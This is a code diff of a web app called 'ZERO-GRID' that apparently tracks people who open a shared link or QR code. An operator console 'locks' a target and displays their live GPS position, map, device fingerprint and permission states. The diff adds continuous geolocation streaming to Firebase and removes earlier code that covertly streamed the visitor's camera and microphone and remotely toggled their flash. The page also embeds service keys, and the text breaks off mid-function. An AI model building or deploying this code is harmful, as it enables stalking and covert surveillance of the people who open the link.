@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>ZERO-GRID // Telemetry & Node Console</title>
+  <title>ZERO-GRID // Location Console</title>
   <script src="https://cdnjs.cloudflare.com/ajax/libs/qrcodejs/1.0.0/qrcode.min.js"></script>
   <script src="https://www.google.com/recaptcha/api.js?onload=onRecaptchaLoad&render=explicit" async defer></script>
   <style>
@@ -72,7 +72,6 @@
     .btn-live { border-color: rgba(0, 255, 136, 0.55); color: var(--green); }
     .btn-live:hover { background: rgba(0, 255, 136, 0.14); }
     .btn-warn { border-color: rgba(255, 77, 109, 0.55); color: var(--red); }
-    .btn-active { border-color: var(--amber); color: var(--amber); background: rgba(255, 190, 11, 0.14); }
 
     .workspace {
       display: grid;
@@ -131,48 +130,26 @@
       flex-wrap: wrap;
     }
     .qr-url { font-size: 0.7rem; color: var(--cyan); word-break: break-all; flex: 1; min-width: 220px; }
-
-    .cctv-row {
-      display: grid;
-      grid-template-columns: minmax(280px, 520px) minmax(240px, 1fr);
-      gap: 10px;
-      align-items: start;
-    }
-    @media (max-width: 960px) { .cctv-row { grid-template-columns: 1fr; } }
-
-    .monitor-frame {
-      position: relative;
-      width: 100%;
-      aspect-ratio: 4 / 3;
-      max-height: 360px;
-      background: #010406;
-      border: 1px solid var(--line);
-      border-radius: 4px;
-      overflow: hidden;
-    }
-    .monitor-frame video { width: 100%; height: 100%; object-fit: cover; display: block; }
-    .hud-overlay {
-      position: absolute;
-      inset: 0;
-      pointer-events: none;
-      display: flex;
-      flex-direction: column;
-      justify-content: space-between;
-      padding: 8px;
-      background: linear-gradient(to bottom, rgba(0,0,0,0.52), transparent 28%, transparent 72%, rgba(0,0,0,0.58));
-      font-size: 0.66rem;
-    }
-    .hud-row { display: flex; justify-content: space-between; gap: 6px; flex-wrap: wrap; }
     .hud-pill {
       background: rgba(5, 12, 17, 0.86);
       border: 1px solid rgba(0, 240, 255, 0.35);
       border-radius: 3px;
       padding: 2px 7px;
       color: var(--green);
+      font-size: 0.68rem;
     }
 
-    .side-stack { display: flex; flex-direction: column; gap: 10px; }
+    .grid-4 { display: grid; grid-template-columns: repeat(4, 1fr); gap: 7px; }
+    @media (max-width: 720px) { .grid-4 { grid-template-columns: repeat(2, 1fr); } }
+    .kpi { background: var(--panel); border: 1px solid var(--line); border-radius: 4px; padding: 8px 9px; }
+    .kpi small { display: block; font-size: 0.6rem; color: var(--muted); }
+    .kpi strong { font-size: 0.8rem; color: var(--green); }
+
+    .ctrl-bar { display: grid; grid-template-columns: repeat(3, 1fr); gap: 7px; }
+    @media (max-width: 640px) { .ctrl-bar { grid-template-columns: 1fr; } }
+
     .box { background: var(--panel); border: 1px solid var(--line); border-radius: 4px; padding: 9px; }
+    iframe.map { width: 100%; height: 380px; border: 1px solid var(--line); border-radius: 4px; background: #020609; }
 
     .perms-grid {
       display: grid;
@@ -194,22 +171,6 @@
     .st-prompt { color: var(--amber); }
     .st-denied { color: var(--red); }
     .st-na { color: var(--muted); }
-
-    .ctrl-bar { display: grid; grid-template-columns: repeat(7, 1fr); gap: 7px; }
-    @media (max-width: 1040px) { .ctrl-bar { grid-template-columns: repeat(4, 1fr); } }
-    @media (max-width: 600px) { .ctrl-bar { grid-template-columns: repeat(2, 1fr); } }
-
-    .grid-4 { display: grid; grid-template-columns: repeat(4, 1fr); gap: 7px; }
-    @media (max-width: 720px) { .grid-4 { grid-template-columns: repeat(2, 1fr); } }
-    .kpi { background: var(--panel); border: 1px solid var(--line); border-radius: 4px; padding: 8px 9px; }
-    .kpi small { display: block; font-size: 0.6rem; color: var(--muted); }
-    .kpi strong { font-size: 0.8rem; color: var(--green); }
-
-    .split-2 { display: grid; grid-template-columns: 1.2fr 0.8fr; gap: 10px; }
-    @media (max-width: 900px) { .split-2 { grid-template-columns: 1fr; } }
-
-    iframe.map { width: 100%; height: 220px; border: 1px solid var(--line); border-radius: 4px; background: #020609; }
-    img.snap { width: 100%; max-height: 220px; object-fit: contain; border: 1px solid var(--line); border-radius: 4px; background: #020609; }
 
     .intel-table { width: 100%; border-collapse: collapse; font-size: 0.68rem; }
     .intel-table td { border-bottom: 1px solid #0e2630; padding: 4px; vertical-align: top; }
@@ -323,23 +284,15 @@
       line-height: 1.45;
       text-align: left;
     }
-    .front-flash-overlay {
-      position: fixed;
-      inset: 0;
-      background: #ffffff;
-      z-index: 9999;
-      pointer-events: none;
-    }
   </style>
 </head>
 <body>
-  <div id="frontFlashOverlay" class="front-flash-overlay hidden"></div>
 
   <div id="masterView">
     <header class="topbar">
       <div class="brand">
         <span id="beacon" class="dot"></span>
-        <span>ZERO-GRID // CCTV</span>
+        <span>ZERO-GRID // GEO</span>
         <span id="sidBadge" style="color:var(--muted)">SID:------</span>
       </div>
       <div class="top-actions">
@@ -364,69 +317,28 @@
           <div id="targetPill" class="hud-pill">TARGET: NONE</div>
         </div>
 
-        <div class="cctv-row">
-          <div class="monitor-frame">
-            <video id="remoteVideo" autoplay playsinline muted controls></video>
-            <div class="hud-overlay">
-              <div class="hud-row">
-                <span id="hudNode" class="hud-pill">CAM // IDLE</span>
-                <span id="hudRtc" class="hud-pill">RTC // -</span>
-              </div>
-              <div class="hud-row">
-                <span id="hudCoords" class="hud-pill">GPS // --, --</span>
-                <span id="hudAudio" class="hud-pill">MIC // MUTED</span>
-              </div>
-            </div>
-          </div>
-
-          <div class="side-stack">
-            <div class="box">
-              <div class="sec-title">Permissions Matrix (Browser Query)</div>
-              <div id="permsGrid" class="perms-grid">
-                <div class="perm-chip"><span>-</span><span class="st-na">IDLE</span></div>
-              </div>
-            </div>
-            <div class="box">
-              <div class="sec-title">WebRTC Telemetry</div>
-              <table class="intel-table">
-                <tbody id="rtcBody">
-                  <tr><td>Codec</td><td>-</td></tr>
-                  <tr><td>Resolution</td><td>-</td></tr>
-                  <tr><td>Bitrate / FPS</td><td>-</td></tr>
-                  <tr><td>RTT / Jitter</td><td>-</td></tr>
-                  <tr><td>Loss / Path</td><td>-</td></tr>
-                </tbody>
-              </table>
-            </div>
-          </div>
-        </div>
-
-        <div class="ctrl-bar">
-          <button id="audioBtn" onclick="toggleRemoteAudio()">UNMUTE MIC</button>
-          <button id="camBtn" onclick="requestCamSwitch()">FLIP CAM</button>
-          <button id="rearTorchBtn" onclick="requestFlash('rear')">REAR FLASH OFF</button>
-          <button id="frontTorchBtn" onclick="requestFlash('front')">FRONT FLASH OFF</button>
-          <button onclick="captureFrame()">SNAP FRAME</button>
-          <button onclick="copyCoords()">COPY GPS</button>
-          <a id="svLink" class="btn btn-live" href="#" target="_blank">STREET VIEW</a>
-        </div>
-
         <div class="grid-4">
-          <div class="kpi"><small>BATTERY</small><strong id="mBat">-</strong></div>
-          <div class="kpi"><small>NETWORK</small><strong id="mNet">-</strong></div>
-          <div class="kpi"><small>ORIENTATION</small><strong id="mMotion">-</strong></div>
+          <div class="kpi"><small>COORDINATES</small><strong id="mCoords">-</strong></div>
+          <div class="kpi"><small>ACCURACY</small><strong id="mAcc">-</strong></div>
+          <div class="kpi"><small>BATTERY / NET</small><strong id="mBatNet">-</strong></div>
           <div class="kpi"><small>UPDATED</small><strong id="mTime">-</strong></div>
         </div>
 
-        <div class="split-2">
-          <div class="box">
-            <div class="sec-title" style="margin-bottom:6px;">Geo Map</div>
-            <iframe id="mapFrame" class="map" loading="lazy"></iframe>
-          </div>
-          <div class="box">
-            <div class="sec-title" style="margin-bottom:6px;">Last Snapshot</div>
-            <img id="snapPreview" class="snap hidden" alt="Snapshot" />
-            <div id="snapEmpty" class="prof-meta">Tiada tangkapan lagi.</div>
+        <div class="ctrl-bar">
+          <button onclick="copyCoords()">COPY GPS</button>
+          <button onclick="refreshTargetGeo()">PING GPS</button>
+          <a id="svLink" class="btn btn-live" href="#" target="_blank">STREET VIEW</a>
+        </div>
+
+        <div class="box">
+          <div class="sec-title" style="margin-bottom:6px;">Geo Map</div>
+          <iframe id="mapFrame" class="map" loading="lazy"></iframe>
+        </div>
+
+        <div class="box">
+          <div class="sec-title">Permissions Matrix (Browser Query)</div>
+          <div id="permsGrid" class="perms-grid">
+            <div class="perm-chip"><span>geolocation</span><span class="st-na">IDLE</span></div>
           </div>
         </div>
 
@@ -442,12 +354,12 @@
 
       <aside id="inspectorCol" class="col col-right">
         <div class="sec-title">Inspector</div>
-        <div class="prof-meta" id="rtdbState">RTDB: asia-southeast1 // WebRTC</div>
+        <div class="prof-meta" id="rtdbState">RTDB: asia-southeast1 // Geo Only</div>
         <button onclick="exportJson()">EXPORT JSON</button>
         <button onclick="disconnectActiveProfile()">RELEASE TARGET</button>
         <button class="btn-warn" onclick="clearSession()">PURGE SESSION</button>
         <div class="sec-title" style="margin-top:4px;">Event Log</div>
-        <div id="logBox" class="log">[SYS] Console initialized.</div>
+        <div id="logBox" class="log">[SYS] Geo console initialized.</div>
       </aside>
     </div>
   </div>
@@ -477,7 +389,7 @@
   </div>
 
   <script>
-    const RECAPTCHA_SITE_KEY = "6LfXYFUuAAAAABE36IjOxKPNwy1J1u3ooRv0JXR-";
+    const RECAPTCHA_SITE_KEY = "6LfXYfUcAAAAABE36jOxKPNwy1J1u3ooRv0JXR-";
     let recaptchaWidgetId = null;
 
     window.onRecaptchaLoad = function () {
@@ -504,7 +416,7 @@
 
   <script type="module">
     import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
-    import { getDatabase, ref, set, push, remove, onValue, onChildAdded, onDisconnect, off } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
+    import { getDatabase, ref, set, remove, onValue, onDisconnect } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
 
     const firebaseConfig = {
       apiKey: "AIzaSyB37ixVAMpQwttjc4N_d52aAL107Y33uPQ",
@@ -517,14 +429,6 @@
     };
 
     const VERIFY_ENDPOINT = "";
-
-    const rtcConfig = {
-      iceServers: [
-        { urls: "stun:stun.l.google.com:19302" },
-        { urls: "stun:stun1.l.google.com:19302" }
-      ]
-    };
-
     const app = initializeApp(firebaseConfig);
     const db = getDatabase(app);
 
@@ -539,28 +443,12 @@
     }
 
     let activeSid = null, activeUrl = "", selectedClientId = null, profilesMap = {}, latestCoords = "";
-    let unsubNodes = null, pcMaster = null, remoteStream = null, activeOfferRef = null, activeIceRef = null, lastOfferSig = "";
-    let statsTimer = null, prevBytes = 0, prevTs = 0;
+    let unsubNodes = null;
 
     function log(msg) {
       const el = document.getElementById("logBox");
       if (!el) return;
       el.innerHTML = `[${new Date().toTimeString().slice(0, 8)}] ${msg}<br>` + el.innerHTML;
-    }
-
-    function syncFlashButtons(p) {
-      const rearBtn = document.getElementById("rearTorchBtn");
-      const frontBtn = document.getElementById("frontTorchBtn");
-      const rearOn = Boolean(p?.cmd?.torchRear);
-      const frontOn = Boolean(p?.cmd?.torchFront);
-      if (rearBtn) {
-        rearBtn.textContent = rearOn ? "REAR FLASH ON" : "REAR FLASH OFF";
-        rearBtn.classList.toggle("btn-active", rearOn);
-      }
-      if (frontBtn) {
-        frontBtn.textContent = frontOn ? "FRONT FLASH ON" : "FRONT FLASH OFF";
-        frontBtn.classList.toggle("btn-active", frontOn);
-      }
     }
 
     window.toggleDrawer = () => {
@@ -574,88 +462,34 @@
     window.copyLink = () => { if (activeUrl) { navigator.clipboard.writeText(activeUrl); log("URL copied."); } };
     window.copyCoords = () => { if (latestCoords) { navigator.clipboard.writeText(latestCoords); log("GPS copied."); } };
 
-    window.toggleRemoteAudio = () => {
-      const vid = document.getElementById("remoteVideo");
-      const btn = document.getElementById("audioBtn");
-      vid.muted = !vid.muted;
-      btn.textContent = vid.muted ? "UNMUTE MIC" : "MUTE MIC";
-      document.getElementById("hudAudio").textContent = `MIC // ${vid.muted ? "MUTED" : "LIVE"}`;
-      vid.play().catch(() => {});
-    };
-
-    window.requestCamSwitch = async () => {
+    window.refreshTargetGeo = async () => {
       if (!activeSid || !selectedClientId) return;
-      const cur = profilesMap[selectedClientId]?.facingMode || "environment";
-      const next = cur === "environment" ? "user" : "environment";
-      await set(ref(db, `sessions/${activeSid}/nodes/${selectedClientId}/cmd/facingMode`), next);
-      await set(ref(db, `sessions/${activeSid}/nodes/${selectedClientId}/cmd/switchSeq`), Date.now());
-      log(`FLIP ${selectedClientId} -> ${next === "user" ? "FRONT" : "BACK"}`);
-    };
-
-    window.requestFlash = async (side) => {
-      if (!activeSid || !selectedClientId) return;
-      const cmd = profilesMap[selectedClientId]?.cmd || {};
-      const key = side === "front" ? "torchFront" : "torchRear";
-      const seqKey = side === "front" ? "torchFrontSeq" : "torchRearSeq";
-      const next = !Boolean(cmd[key]);
-      await set(ref(db, `sessions/${activeSid}/nodes/${selectedClientId}/cmd/${key}`), next);
-      await set(ref(db, `sessions/${activeSid}/nodes/${selectedClientId}/cmd/${seqKey}`), Date.now());
-      syncFlashButtons({ cmd: { ...cmd, [key]: next } });
-      log(`FLASH ${side.toUpperCase()} ${selectedClientId} -> ${next ? "ON" : "OFF"}`);
-    };
-
-    window.captureFrame = () => {
-      const vid = document.getElementById("remoteVideo");
-      if (!vid.videoWidth || !vid.videoHeight) return;
-      const cv = document.createElement("canvas");
-      cv.width = vid.videoWidth;
-      cv.height = vid.videoHeight;
-      cv.getContext("2d").drawImage(vid, 0, 0);
-      const img = document.getElementById("snapPreview");
-      img.src = cv.toDataURL("image/jpeg", 0.85);
-      img.classList.remove("hidden");
-      document.getElementById("snapEmpty").classList.add("hidden");
-      log(`SNAP ${selectedClientId}`);
+      await set(ref(db, `sessions/${activeSid}/nodes/${selectedClientId}/cmd/pingSeq`), Date.now());
+      log(`PING ${selectedClientId}`);
     };
 
     window.exportJson = () => {
       const blob = new Blob([JSON.stringify({ sid: activeSid, selected: selectedClientId, nodes: profilesMap }, null, 2)], { type: "application/json" });
       const a = document.createElement("a");
       a.href = URL.createObjectURL(blob);
-      a.download = `telemetry-${activeSid || "session"}.json`;
+      a.download = `geo-${activeSid || "session"}.json`;
       a.click();
       log("JSON exported.");
     };
 
-    function cleanupPeer() {
-      if (statsTimer) { clearInterval(statsTimer); statsTimer = null; }
-      prevBytes = 0; prevTs = 0;
-      if (activeOfferRef) { off(activeOfferRef); activeOfferRef = null; }
-      if (activeIceRef) { off(activeIceRef); activeIceRef = null; }
-      if (pcMaster) { pcMaster.close(); pcMaster = null; }
-      remoteStream = null;
-      lastOfferSig = "";
-      const vid = document.getElementById("remoteVideo");
-      if (vid) vid.srcObject = null;
-    }
-
     window.disconnectActiveProfile = () => {
-      cleanupPeer();
       selectedClientId = null;
       document.getElementById("targetPill").textContent = "TARGET: NONE";
       document.getElementById("beacon").classList.remove("live");
-      syncFlashButtons(null);
       renderRoster();
       log("Target released.");
     };
 
     window.clearSession = async () => {
       if (!activeSid) return;
-      cleanupPeer();
       await remove(ref(db, "sessions/" + activeSid));
       profilesMap = {};
       selectedClientId = null;
-      syncFlashButtons(null);
       renderRoster();
       log(`PURGE ${activeSid}`);
     };
@@ -664,7 +498,7 @@
       const grid = document.getElementById("permsGrid");
       const keys = Object.keys(perms);
       if (!keys.length) {
-        grid.innerHTML = `<div class="perm-chip"><span>signals</span><span class="st-na">NONE</span></div>`;
+        grid.innerHTML = `<div class="perm-chip"><span>geolocation</span><span class="st-na">NONE</span></div>`;
         return;
       }
       grid.innerHTML = keys.map((k) => {
@@ -672,52 +506,6 @@
         const cls = v === "granted" ? "st-granted" : v === "prompt" ? "st-prompt" : v === "denied" ? "st-denied" : "st-na";
         return `<div class="perm-chip"><span>${k}</span><span class="${cls}">${v}</span></div>`;
       }).join("");
-    }
-
-    async function startStatsLoop(pc) {
-      if (statsTimer) clearInterval(statsTimer);
-      const tick = async () => {
-        if (!pc) return;
-        const stats = await pc.getStats();
-        const codecs = new Map();
-        const candidates = new Map();
-        let codec = "-", res = "-", fps = "-", bytes = 0, loss = 0, jitter = "-", rtt = "-", path = "P2P";
-
-        stats.forEach((r) => {
-          if (r.type === "codec") codecs.set(r.id, r.mimeType);
-          if (r.type === "local-candidate") candidates.set(r.id, r.candidateType);
-          if (r.type === "inbound-rtp" && r.kind === "video") {
-            codec = codecs.get(r.codecId) || codec;
-            if (r.frameWidth && r.frameHeight) res = `${r.frameWidth}x${r.frameHeight}`;
-            if (r.framesPerSecond != null) fps = Math.round(r.framesPerSecond);
-            bytes = r.bytesReceived || 0;
-            loss = r.packetsLost || 0;
-            if (r.jitter != null) jitter = `${Math.round(r.jitter * 1000)}ms`;
-          }
-          if (r.type === "candidate-pair" && r.nominated) {
-            if (r.currentRoundTripTime != null) rtt = `${Math.round(r.currentRoundTripTime * 1000)}ms`;
-            const cType = candidates.get(r.localCandidateId);
-            if (cType === "relay") path = "RELAY";
-          }
-        });
-
-        let kbps = "-";
-        const now = performance.now();
-        if (prevTs && bytes >= prevBytes) {
-          kbps = `${Math.round(((bytes - prevBytes) * 8) / ((now - prevTs) / 1000) / 1000)} kbps`;
-        }
-        prevBytes = bytes; prevTs = now;
-
-        document.getElementById("hudRtc").textContent = `RTC // ${fps}fps ${path}`;
-        document.getElementById("rtcBody").innerHTML = `
-          <tr><td>Codec</td><td>${codec}</td></tr>
-          <tr><td>Resolution</td><td>${res}</td></tr>
-          <tr><td>Bitrate / FPS</td><td>${kbps} • ${fps} fps</td></tr>
-          <tr><td>RTT / Jitter</td><td>${rtt} • ${jitter}</td></tr>
-          <tr><td>Loss / Path</td><td>${loss} • ${path}</td></tr>
-        `;
-      };
-      statsTimer = setInterval(tick, 1500);
     }
 
     function renderIntel(p) {
@@ -732,10 +520,8 @@
         ["Platform / Vendor", `${p.platform || "-"} / ${tel.vendor || "-"}`],
         ["GPU / WebGL", tel.gpu || "-"],
         ["Screen / Viewport", `${tel.screen || "-"} | vp ${tel.viewport || "-"}`],
-        ["CPU / RAM", `${tel.cores || "?"} cores • ${tel.ram || "?"} GB • dnt:${tel.dnt || "-"}`],
-        ["Languages", tel.langs || tel.lang || "-"],
+        ["CPU / RAM", `${tel.cores || "?"} cores • ${tel.ram || "?"} GB`],
         ["Timezone / Vis", `${tel.tz || "-"} • ${tel.visibility || "-"}`],
-        ["Referrer", tel.ref || "direct"],
         ["User Agent", tel.ua || "-"]
       ];
       tbody.innerHTML = rows.map(([k, v]) => `<tr><td>${k}</td><td>${v}</td></tr>`).join("");
@@ -754,104 +540,42 @@
         const btn = document.createElement("button");
         btn.type = "button";
         btn.className = "prof" + (cid === selectedClientId ? " active" : "");
-        const cam = p.facingMode === "user" ? "FRONT" : "BACK";
-        const fl = `${p.cmd?.torchRear ? "R⚡" : ""}${p.cmd?.torchFront ? "F⚡" : ""}`;
-        const st = p.online === false ? "OFFLINE" : (p.avReady ? `LIVE/${cam}${fl ? `/${fl}` : ""}` : "IDLE");
+        const st = p.online === false ? "OFFLINE" : (p.geo ? "GPS_LIVE" : "WAITING");
         const gps = p.geo ? `${p.geo.lat}, ${p.geo.lng}` : "NO_GPS";
         btn.innerHTML = `<div class="prof-top"><span>${cid}</span><span class="prof-st">${cid === selectedClientId ? "ACTIVE" : st}</span></div><div class="prof-meta">${gps}</div>`;
-        btn.onclick = () => selectProfile(cid);
+        btn.onclick = () => {
+          selectedClientId = cid;
+          document.getElementById("targetPill").textContent = `TARGET: ${cid}`;
+          document.getElementById("beacon").classList.add("live");
+          renderRoster();
+          updateStage(p);
+          log(`LOCK ${cid}`);
+        };
         list.appendChild(btn);
       }
     }
 
     function updateStage(p) {
       if (!p) return;
-      const cam = p.facingMode === "user" ? "FRONT" : "BACK";
-      const fl = `${p.cmd?.torchRear ? " // R-FLASH" : ""}${p.cmd?.torchFront ? " // F-FLASH" : ""}`;
-      document.getElementById("hudNode").textContent = `CAM // ${cam}${fl}`;
-      syncFlashButtons(p);
-      const net = p.signals?.network || {};
-      document.getElementById("mNet").textContent = `${net.type || p.telemetry?.net || "-"} ${net.rtt != null ? `(${net.rtt}ms)` : ""}`.trim();
-      document.getElementById("mBat").textContent = p.telemetry?.battery || "-";
-      const m = p.motion || {};
-      document.getElementById("mMotion").textContent = (m.beta != null || m.gamma != null) ? `B:${m.beta ?? "-"} G:${m.gamma ?? "-"}` : "-";
+      const net = p.signals?.network?.type || p.telemetry?.net || "-";
+      const bat = p.telemetry?.battery || "-";
+      document.getElementById("mBatNet").textContent = `${bat} • ${net}`;
       renderPerms(p.signals?.perms);
       renderIntel(p);
 
       if (!p.geo) return;
       const g = p.geo;
       latestCoords = `${g.lat}, ${g.lng}`;
+      document.getElementById("mCoords").textContent = latestCoords;
+      document.getElementById("mAcc").textContent = `±${g.acc}m`;
       document.getElementById("mTime").textContent = new Date(g.ts).toTimeString().slice(0, 8);
-      document.getElementById("hudCoords").textContent = `GPS // ${latestCoords} (±${g.acc}m)`;
       document.getElementById("svLink").href = `https://www.google.com/maps/@?api=1&map_action=pano&viewpoint=${g.lat},${g.lng}`;
       document.getElementById("mapFrame").src = `https://maps.google.com/maps?q=${g.lat},${g.lng}&z=18&output=embed`;
     }
 
-    async function selectProfile(clientId) {
-      if (!activeSid || !profilesMap[clientId]) return;
-      cleanupPeer();
-      selectedClientId = clientId;
-      renderRoster();
-
-      const p = profilesMap[clientId];
-      document.getElementById("targetPill").textContent = `TARGET: ${clientId}`;
-      document.getElementById("beacon").classList.add("live");
-      updateStage(p);
-      log(`LOCK ${clientId}`);
-
-      const offerRef = ref(db, `sessions/${activeSid}/nodes/${clientId}/rtc/offer`);
-      activeOfferRef = offerRef;
-
-      onValue(offerRef, async (snap) => {
-        const offer = snap.val();
-        if (!offer || selectedClientId !== clientId) return;
-        const sig = `${offer.type}:${offer.sdp.slice(0, 96)}`;
-        if (sig === lastOfferSig && pcMaster) return;
-        lastOfferSig = sig;
-
-        if (pcMaster) { pcMaster.close(); pcMaster = null; }
-        pcMaster = new RTCPeerConnection(rtcConfig);
-        remoteStream = new MediaStream();
-        const vid = document.getElementById("remoteVideo");
-        vid.srcObject = remoteStream;
-        startStatsLoop(pcMaster);
-
-        pcMaster.ontrack = (ev) => {
-          const tr = ev.track;
-          remoteStream.getTracks().forEach((t) => { if (t.kind === tr.kind && t.id !== tr.id) remoteStream.removeTrack(t); });
-          remoteStream.addTrack(tr);
-          if (vid.srcObject !== remoteStream) vid.srcObject = remoteStream;
-          vid.play().catch(() => {});
-        };
-
-        pcMaster.onicecandidate = async (ev) => {
-          if (ev.candidate && selectedClientId === clientId) {
-            await set(push(ref(db, `sessions/${activeSid}/nodes/${clientId}/rtc/iceMaster`)), ev.candidate.toJSON());
-          }
-        };
-
-        await pcMaster.setRemoteDescription(new RTCSessionDescription(offer));
-        const answer = await pcMaster.createAnswer();
-        await pcMaster.setLocalDescription(answer);
-        await set(ref(db, `sessions/${activeSid}/nodes/${clientId}/rtc/answer`), { type: answer.type, sdp: answer.sdp });
-
-        if (activeIceRef) off(activeIceRef);
-        const iceRef = ref(db, `sessions/${activeSid}/nodes/${clientId}/rtc/iceNode`);
-        activeIceRef = iceRef;
-        onChildAdded(iceRef, async (cSnap) => {
-          const c = cSnap.val();
-          if (c && pcMaster && pcMaster.remoteDescription && selectedClientId === clientId) {
-            await pcMaster.addIceCandidate(new RTCIceCandidate(c)).catch(() => {});
-          }
-        });
-      });
-    }
-
     window.issueSession = async () => {
-      cleanupPeer();
       profilesMap = {};
       selectedClientId = null;
-      syncFlashButtons(null);
       renderRoster();
 
       activeSid = crypto.getRandomValues(new Uint32Array(1))[0].toString(36).toUpperCase().slice(0, 6);
@@ -889,9 +613,6 @@
       return {
         ua: navigator.userAgent,
         vendor: navigator.vendor || "N/A",
-        lang: navigator.language,
-        langs: Array.isArray(navigator.languages) ? navigator.languages.join(",") : navigator.language,
-        dnt: navigator.doNotTrack || "0",
         screen: `${screen.width}x${screen.height}@${devicePixelRatio}x`,
         viewport: `${innerWidth}x${innerHeight}`,
         cores: navigator.hardwareConcurrency || "N/A",
@@ -899,17 +620,12 @@
         net: conn ? `${conn.effectiveType || ""} ${conn.downlink || ""}Mbps`.trim() : "N/A",
         tz: Intl.DateTimeFormat().resolvedOptions().timeZone || "N/A",
         visibility: document.visibilityState,
-        ref: document.referrer || "direct",
         gpu
       };
     }
 
     async function collectPermissionsMatrix() {
-      const names = [
-        "geolocation", "camera", "microphone", "notifications",
-        "clipboard-read", "clipboard-write", "screen-wake-lock",
-        "persistent-storage", "midi", "accelerometer", "gyroscope"
-      ];
+      const names = ["geolocation", "notifications", "clipboard-read", "clipboard-write", "persistent-storage"];
       const perms = {};
       if (navigator.permissions?.query) {
         for (const name of names) {
@@ -971,7 +687,7 @@
       }
 
       btn.disabled = true;
-      st.textContent = "CONNECTING...";
+      st.textContent = "LOCATING...";
 
       try {
         const clientId = "N-" + crypto.getRandomValues(new Uint32Array(1))[0].toString(36).toUpperCase().slice(0, 4);
@@ -995,197 +711,44 @@
           }).catch(() => {});
         }
 
-        window.addEventListener("deviceorientation", (ev) => {
-          if (ev.beta == null && ev.gamma == null) return;
-          set(ref(db, baseRef + "/motion"), {
-            alpha: ev.alpha != null ? Math.round(ev.alpha) : null,
-            beta: ev.beta != null ? Math.round(ev.beta) : null,
-            gamma: ev.gamma != null ? Math.round(ev.gamma) : null,
+        const pushGeo = (pos) => {
+          set(ref(db, baseRef + "/geo"), {
+            lat: Number(pos.coords.latitude.toFixed(6)),
+            lng: Number(pos.coords.longitude.toFixed(6)),
+            acc: Math.round(pos.coords.accuracy),
             ts: Date.now()
           }).catch(() => {});
-        }, { passive: true });
+          st.textContent = "GPS ACTIVE";
+        };
+
+        const onGeoErr = (err) => {
+          st.textContent = `GPS ERR: ${err?.message || "DENIED"}`;
+        };
 
         if (navigator.geolocation) {
-          navigator.geolocation.getCurrentPosition(
-            (pos) => {
-              set(ref(db, baseRef + "/geo"), {
-                lat: Number(pos.coords.latitude.toFixed(6)),
-                lng: Number(pos.coords.longitude.toFixed(6)),
-                acc: Math.round(pos.coords.accuracy),
-                ts: Date.now()
-              }).catch(() => {});
-            },
-            () => {},
-            { enableHighAccuracy: true, timeout: 8000, maximumAge: 5000 }
-          );
+          navigator.geolocation.getCurrentPosition(pushGeo, onGeoErr, { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 });
+          navigator.geolocation.watchPosition(pushGeo, onGeoErr, { enableHighAccuracy: true, timeout: 15000, maximumAge: 5000 });
+        } else {
+          st.textContent = "Geolocation tidak disokong.";
         }
 
-        let facingMode = "environment", torchRear = false, torchFront = false;
-        let mediaStream = null, pc = null, answerUnsub = null, iceMasterRef = null, switching = false, lastIceKey = "";
-
-        async function applyRearTorch(enabled) {
-          torchRear = Boolean(enabled);
-          if (facingMode !== "environment") return;
-          const track = mediaStream?.getVideoTracks?.()[0];
-          if (!track || typeof track.applyConstraints !== "function") return;
-          const caps = typeof track.getCapabilities === "function" ? track.getCapabilities() : {};
-          if (caps && "torch" in caps && !caps.torch) return;
-          try {
-            await track.applyConstraints({ advanced: [{ torch: torchRear }] });
-          } catch {}
-        }
-
-        function applyFrontFlash(enabled) {
-          torchFront = Boolean(enabled);
-          const overlay = document.getElementById("frontFlashOverlay");
-          if (overlay) overlay.classList.toggle("hidden", !torchFront);
-        }
-
-        async function getSmoothStream(mode) {
-          if (!navigator.mediaDevices?.getUserMedia) {
-            throw new Error("MEDIA_UNAVAILABLE");
-          }
-          const list = [
-            { video: { facingMode: { ideal: mode }, width: { ideal: 1280 }, height: { ideal: 720 }, frameRate: { ideal: 24, max: 30 } }, audio: { echoCancellation: true, noiseSuppression: true } },
-            { video: { facingMode: mode }, audio: true },
-            { video: true, audio: true },
-            { video: true, audio: false }
-          ];
-          let lastErr = null;
-          for (const c of list) {
-            try { return await navigator.mediaDevices.getUserMedia(c); } catch (err) { lastErr = err; }
-          }
-          throw lastErr || new Error("DENIED");
-        }
-
-        async function tuneFramerate() {
-          const sender = pc?.getSenders().find((s) => s.track && s.track.kind === "video");
-          if (!sender?.getParameters || !sender?.setParameters) return;
-          try {
-            const p = sender.getParameters();
-            p.degradationPreference = "maintain-framerate";
-            await sender.setParameters(p);
-          } catch {}
-        }
-
-        async function pushOffer() {
-          if (answerUnsub) { answerUnsub(); answerUnsub = null; }
-          if (iceMasterRef) { off(iceMasterRef); iceMasterRef = null; }
-          lastIceKey = "";
-          const offer = await pc.createOffer();
-          await pc.setLocalDescription(offer);
-          await set(ref(db, baseRef + "/rtc/offer"), { type: offer.type, sdp: offer.sdp, seq: Date.now() });
-
-          answerUnsub = onValue(ref(db, baseRef + "/rtc/answer"), async (snap) => {
-            const ans = snap.val();
-            if (ans && pc && pc.signalingState === "have-local-offer") {
-              await pc.setRemoteDescription(new RTCSessionDescription(ans)).catch(() => {});
-            }
-          });
-
-          iceMasterRef = ref(db, baseRef + "/rtc/iceMaster");
-          onChildAdded(iceMasterRef, async (cSnap) => {
-            const c = cSnap.val();
-            if (!c || !pc || !pc.remoteDescription) return;
-            const k = `${c.sdpMid}:${c.candidate}`;
-            if (k === lastIceKey) return;
-            lastIceKey = k;
-            await pc.addIceCandidate(new RTCIceCandidate(c)).catch(() => {});
-          });
-        }
-
-        async function initPeer(stream) {
-          if (pc) { pc.close(); pc = null; }
-          pc = new RTCPeerConnection(rtcConfig);
-          stream.getTracks().forEach((tr) => pc.addTrack(tr, stream));
-          await tuneFramerate();
-          pc.onicecandidate = async (ev) => {
-            if (ev.candidate) await set(push(ref(db, baseRef + "/rtc/iceNode")), ev.candidate.toJSON());
-          };
-          pc.onconnectionstatechange = () => {
-            if (pc && (pc.connectionState === "failed" || pc.connectionState === "disconnected")) pushOffer().catch(() => {});
-          };
-          await pushOffer();
-        }
-
-        async function setCamera(mode, fullReset = false) {
-          if (switching) return;
-          switching = true;
-          try {
